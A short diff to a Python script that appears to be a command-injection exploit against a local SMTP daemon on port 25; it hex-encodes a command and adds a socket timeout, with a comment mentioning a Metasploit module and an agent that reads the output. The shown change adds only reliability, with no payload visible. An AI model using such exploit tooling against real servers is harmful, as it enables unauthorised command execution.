@@ -149,6 +149,11 @@ for byte in cmd.encode():
     encoded += "\\x" + format(byte, "02x")
 
 s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+# Fail fast if the daemon is wedged or the TCP stack stalls: without this,
+# every recv() blocks forever and the whole injection hangs past the msf
+# multi/general/execute 180 s timeout, so the agent sees an empty response
+# string instead of a Python traceback it can act on.
+s.settimeout(5)
 s.connect(("127.0.0.1", 25))
 s.recv(1024)
 
